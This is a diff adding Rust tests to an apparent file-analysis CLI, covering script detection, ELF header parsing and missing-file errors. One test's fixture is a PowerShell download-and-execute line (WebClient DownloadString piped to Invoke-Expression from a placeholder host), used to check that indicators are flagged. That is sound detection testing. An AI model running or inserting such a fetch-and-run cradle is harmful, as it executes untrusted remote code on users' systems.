@@ -234,3 +234,49 @@ fn signatures_info_reports_database_metadata() {
     assert_eq!(value["algorithm"], "sha256");
     assert!(value["signatures"].as_u64().unwrap() >= 1);
 }
+
+#[test]
+fn analyze_file_reports_script_structure() {
+    let dir = TempDir::new("analyze-script");
+    let file = dir.write(
+        "loader.ps1",
+        b"$client = New-Object Net.WebClient\nInvoke-Expression $client.DownloadString('http://example.invalid/x')\n",
+    );
+
+    let output = run(["analyze", "file", file.to_str().unwrap(), "--json"]);
+    assert!(output.status.success(), "stderr: {}", stderr(&output));
+
+    let value = json(&output);
+    let analysis = &value["analysis"];
+    assert_eq!(analysis["format"], "text");
+    assert_eq!(analysis["script"]["language"], "powershell");
+    assert_eq!(analysis["script"]["detected_by"], "extension");
+    assert!(!analysis["indicators"].as_array().unwrap().is_empty());
+}
+
+#[test]
+fn analyze_file_reports_elf_header() {
+    let dir = TempDir::new("analyze-elf");
+    let mut header = vec![0u8; 64];
+    header[..4].copy_from_slice(b"\x7fELF");
+    header[4] = 2; // 64-bit
+    header[5] = 1; // little endian
+    header[18..20].copy_from_slice(&62u16.to_le_bytes()); // x86-64
+    let file = dir.write("sample.bin", &header);
+
+    let output = run(["analyze", "file", file.to_str().unwrap(), "--json"]);
+    assert!(output.status.success(), "stderr: {}", stderr(&output));
+
+    let value = json(&output);
+    assert_eq!(value["analysis"]["format"], "elf");
+    assert_eq!(value["analysis"]["elf"]["machine"], 62);
+}
+
+#[test]
+fn analyze_missing_file_exits_two() {
+    let dir = TempDir::new("analyze-missing");
+    let missing = dir.path().join("nope.bin");
+    let output = run(["analyze", "file", missing.to_str().unwrap()]);
+    assert_eq!(output.status.code(), Some(2));
+    assert!(stderr(&output).contains("error:"));
+}
